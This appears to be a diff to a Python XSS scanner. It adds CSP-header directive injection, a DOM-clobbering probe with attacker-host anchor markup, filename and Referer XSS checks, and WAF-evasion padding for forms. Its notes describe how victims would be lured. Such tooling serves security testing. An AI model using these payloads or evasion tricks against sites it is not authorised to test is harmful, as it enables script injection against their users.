@@ -1085,6 +1085,76 @@ def _pair_mode(client, url, cands):
     return None
 
 
+CSP_INJECT = (";script-src 'unsafe-inline' 'unsafe-eval' * data: blob:"
+              ";script-src-elem 'unsafe-inline' * data: blob:"
+              ";script-src-attr 'unsafe-inline'")
+CSP_HEADERS = ("content-security-policy",)
+
+
+def _csp_of(resp):
+    out = []
+    try:
+        for k, v in resp.headers.items():
+            if k.lower() in CSP_HEADERS:
+                out.append(str(v))
+    except Exception:
+        pass
+    return ", ".join(out)
+
+
+def _csp_pair(client, url, findings):
+    names = [n for n in params.injectable(url) if not n.startswith(";")]
+    targets = [f for f in findings if (f.get("method") or "GET") == "GET"
+               and not f.get("companion") and f.get("url") == url]
+    if len(names) < 2 or not targets:
+        return []
+    marks = {n: payloads.marker() for n in names}
+    probe = url
+    for n in names:
+        probe = params.set_param(probe, n, _orig_value(url, n) + marks[n])
+    try:
+        r = client.get(probe)
+    except Exception:
+        return []
+    if r is None or _is_block(r):
+        return []
+    csp = _csp_of(r)
+    hit = [n for n in names if marks[n] in csp]
+    out = []
+    for c in hit[:2]:
+        value = _orig_value(url, c) + CSP_INJECT
+        url2 = params.set_param(url, c, value)
+        try:
+            r2 = client.get(url2)
+        except Exception:
+            continue
+        if r2 is None or _is_block(r2) or "script-src-elem 'unsafe-inline'" not in _csp_of(r2):
+            continue
+        for f in targets:
+            if f.get("param") == c:
+                continue
+            f2 = dict(f)
+            f2["url"] = url2
+            f2["companion"] = {c: value}
+            f2["how"] = (f.get("how") or "raw-injection") + "+csp-inject"
+            f2["note"] = ((f.get("note") + "; ") if f.get("note") else "") + \
+                ("%s degeri Content-Security-Policy basligina giriyor; noktali virgulle "
+                 "script-src-elem eklenince ilke gevsiyor" % c)
+            out.append(f2)
+        break
+    return out
+
+
+def _orig_value(url, name):
+    try:
+        for k, v in parse_qsl(urlsplit(url).query, keep_blank_values=True):
+            if k == name:
+                return v
+    except Exception:
+        pass
+    return ""
+
+
 def _strip_mode(send, mk, pr):
     if pr is None or pr.get("mode") != "normal" or not pr.get("refs"):
         return None
@@ -1214,6 +1284,50 @@ def _sanitizer_mode(send, mk, pr):
             "sanitizer": True}
 
 
+def _clobber_probe(send, mk, pr):
+    if pr is None or pr.get("mode") != "normal" or not pr.get("reachable"):
+        return None
+    a, b = mk + "a", mk + "b"
+    u = "https://%s/%s" % (domtaint.ATTACKER_HOST, mk)
+    r = send('%s<a id="%s" name="%s" href="%s">x</a><img name="%s" src="%s">'
+             % (mk, a, b, u, b, u))
+    if r is None or _is_block(r):
+        return None
+    try:
+        body = r.text or ""
+    except Exception:
+        return None
+    m = re.search(r"<[a-z][a-z0-9]*(?:\s+[^\s\"'<>=/]+(?:\s*=\s*(?:\"[^\"]*\"|'[^']*'"
+                  r"|[^\s\"'<>]+))?)*?\s+(?:id|name)\s*=\s*[\"']?(?:"
+                  + re.escape(a) + "|" + re.escape(b) + ")", body, re.IGNORECASE)
+    if not m or detect.enclosing_element(body, a) or detect.enclosing_element(body, b):
+        return None
+    end = body.find(">", m.start())
+    tag = body[m.start():end + 1 if end >= 0 else m.start() + 400]
+    flags = {
+        "name": bool(re.search(r"\bname\s*=\s*[\"']?" + re.escape(b), tag, re.IGNORECASE)),
+        "href": domtaint.ATTACKER_HOST in tag,
+        "img": bool(re.search(r"<img\b[^<>]*\bname\s*=\s*[\"']?" + re.escape(b), body,
+                              re.IGNORECASE)),
+    }
+    return {"status": r.status_code, "body": body, "flags": flags}
+
+
+def _clobber_finding(method, url, param, mk, cl):
+    cm = {c: False for c in detect.PROBE_TAIL}
+    f = _finding(method, url, param, _synthetic_refs(["html"]), cm, [], cl["status"],
+                 cl["body"], mk)
+    f["how"] = "sanitized-html"
+    f["probe"] = "clobber"
+    f["clobber"] = cl["flags"]
+    f["severity"] = "low"
+    f["payload"] = '<a id=x name=y href=//%s/>' % domtaint.ATTACKER_HOST
+    f["note"] = ("temizleyici betik calistiran her seyi siliyor ama id ve name "
+                 "ozniteliklerini birakiyor; sayfa betikleri bu adlarla genel degisken "
+                 "okuyorsa DOM ezme ile calistirma mumkun")
+    return f
+
+
 def _tag_finding(url, param, mk, tm, method="GET"):
     cm = {c: True for c in detect.PROBE_TAIL}
     f = _finding(method, url, param, _synthetic_refs([tm.get("ctx") or "html"]), cm,
@@ -1244,7 +1358,7 @@ def _weak(f):
 
 
 def _transport_pass(client, url, name, pr, payloads_list, evade, orig_blocked,
-                    mk_send=None, method="GET", orig=None):
+                    mk_send=None, method="GET", orig=None, form=False):
     if pr is None:
         return None
     if orig is None:
@@ -1259,8 +1373,11 @@ def _transport_pass(client, url, name, pr, payloads_list, evade, orig_blocked,
     if (reflected or (mode == "normal" and pr.get("reachable"))) \
             and not all(cm.get(c) for c in "<\"'"):
         specs += transport.char_specs(pr.get("ctfull") or "", pr.get("body") or "")
-    if mode == "waf" or pr.get("waf_split"):
+    if mode == "waf" or pr.get("waf_split") or (
+            (reflected or (mode == "normal" and pr.get("reachable"))) and not cm.get("<")):
         specs += transport.pad_specs(post=(method != "GET"))
+    if form:
+        specs = transport.form_specs(specs)
     fallback = None
     for spec in specs[:TRANSPORT_MAX]:
         mk2 = payloads.marker()
@@ -1347,6 +1464,12 @@ def scan_url(client, url, payloads_list=None, blind=None, evade=False, recall=Fa
             tf = _transport_pass(client, url, name, pr, payloads_list, evade, orig_blocked)
             if tf is not None and (f is None or not _weak(tf)):
                 f = tf
+        if f is None and not recall:
+            cl = _clobber_probe(send, mk, pr)
+            if cl is not None:
+                f = _clobber_finding("GET", url, name, mk, cl)
+                _log_param({"mode": "clobber", "status": cl["status"]}, "GET", url, name,
+                           "bulgu", f, working=[])
         if f is not None:
             findings.append(f)
         elif hpp:
@@ -1380,6 +1503,8 @@ def scan_url(client, url, payloads_list=None, blind=None, evade=False, recall=Fa
             findings = [x for x in findings if x.get("working_payloads")
                         or x.get("param") not in drop]
             findings.append(f)
+    if findings and only is None and not recall:
+        findings.extend(_csp_pair(client, url, findings))
     if not findings and only is None and not recall and NAME_SCAN:
         f = _scan_param_name(client, url, payloads_list, evade, orig_blocked)
         if f is not None:
@@ -1416,10 +1541,32 @@ def _scan_param_name(client, url, payloads_list, evade, orig_blocked):
 
 
 def scan_form(client, action, fields, payloads_list=None, blind=None, evade=False,
-              json_body=False, multipart=False, values=None, recall=False):
+              json_body=False, multipart=False, values=None, recall=False, files=None):
     findings = []
     blind_sent = []
     method = "POST-JSON" if json_body else "POST"
+    for name in ([] if json_body else list(files or [])):
+        mk = payloads.marker()
+
+        def fsend(p, _n=name):
+            body = {f: _field_default(f, values) for f in fields}
+            try:
+                return client.post_file(action, body, _n, p)
+            except Exception:
+                return None
+
+        pr = _probe_reflection(fsend, mk, recall, allow_shape=False)
+        f = _build_finding(pr, "POST", action, name, mk,
+                           payloads_list, fsend, client, evade, recall)
+        if f is not None:
+            f["form_fields"] = list(fields)
+            f["form_values"] = {n: _field_default(n, values) for n in fields}
+            f["multipart"] = True
+            f["file_field"] = True
+            f["note"] = ((f.get("note") + "; ") if f.get("note") else "") + \
+                ("yuklenen dosyanin ADI yanita yaziliyor; kurban bu adla dosya yuklemeye "
+                 "ikna edilmeli ya da ad saklanip baskasina gosteriliyor olmali")
+            findings.append(f)
     for name in fields:
         mk = payloads.marker()
 
@@ -1449,6 +1596,27 @@ def scan_form(client, action, fields, payloads_list=None, blind=None, evade=Fals
                 f = _tag_finding(action, name, mk, tm, method)
                 _log_param({"mode": "tag", "status": tm["status"]}, method, action, name,
                            "bulgu", f, working=tm["working"])
+        if not recall and not json_body and _weak(f):
+            def mk_send(spec, _n=name):
+                def tsend(p):
+                    body = {x: (transport.field(spec, p) if x == _n
+                                else _field_default(x, values)) for x in fields}
+                    try:
+                        return client.post(action, body, multipart=multipart)
+                    except Exception:
+                        return None
+                return tsend
+            tf = _transport_pass(client, action, name, pr, payloads_list, evade, None,
+                                 mk_send=mk_send, method=method,
+                                 orig=_field_default(name, values), form=True)
+            if tf is not None and (f is None or not _weak(tf)):
+                f = tf
+        if f is None and not recall and not json_body:
+            cl = _clobber_probe(send, mk, pr)
+            if cl is not None:
+                f = _clobber_finding(method, action, name, mk, cl)
+                _log_param({"mode": "clobber", "status": cl["status"]}, method, action,
+                           name, "bulgu", f, working=[])
         if f is not None:
             f["form_fields"] = list(fields)
             f["form_values"] = {n: _field_default(n, values) for n in fields}
@@ -1487,13 +1655,8 @@ def _session_cookie_map(client):
     return jar
 
 
-def _header_probe_value(hname, probe):
-    low = hname.lower()
-    if low in ("referer", "origin", "x-forwarded-host"):
-        return "https://xpars.example/" + probe
-    if "ip" in low or "forwarded-for" in low:
-        return "127.0.0.1, " + probe
-    return probe
+def _header_probe_value(hname, probe, wrap_kind=None):
+    return transport.header_value(hname, probe, wrap_kind)
 
 
 def scan_headers(client, url, payloads_list=None, evade=False, cookie_probe=True,
@@ -1513,6 +1676,25 @@ def scan_headers(client, url, payloads_list=None, evade=False, cookie_probe=True
                            payloads_list, send, client, evade, recall)
         if f is not None:
             findings.append(f)
+        if hname == "Referer" and (f is None or _weak(f)):
+            mk = payloads.marker()
+
+            def rsend(p):
+                try:
+                    return client.get(url, headers={
+                        "Referer": _header_probe_value("Referer", p, "refq")})
+                except Exception:
+                    return None
+
+            rf = _build_finding(_probe_reflection(rsend, mk, recall, allow_shape=False),
+                                "HEADER", url, "Referer", mk,
+                                payloads_list, rsend, client, evade, recall)
+            if rf is not None:
+                rf["header_wrap"] = "refq"
+                rf["note"] = ((rf.get("note") + "; ") if rf.get("note") else "") + \
+                    ("Referer adresindeki sorgu parametresi cozulup yaziliyor; saldirgan "
+                     "sayfasi referrer ilkesini unsafe-url yapip kurbani yonlendirir")
+                findings.append(rf)
     if cookie_probe:
         session_cookies = _session_cookie_map(client)
         for cname in COOKIE_NAMES:
@@ -2246,7 +2428,9 @@ def scan(client, urls, threads=8, payloads_list=None, blind=None, post_forms=Non
             else:
                 futures[pool.submit(scan_form, client, item["action"],
                                     item["fields"], payloads_list, blind, evade,
-                                    False, multipart, item.get("values"), recall)] = ("POST", item)
+                                    False, multipart or bool(item.get("multipart")),
+                                    item.get("values"), recall,
+                                    item.get("files"))] = ("POST", item)
         total = len(futures)
         done = 0
         for fut in cf.as_completed(futures):
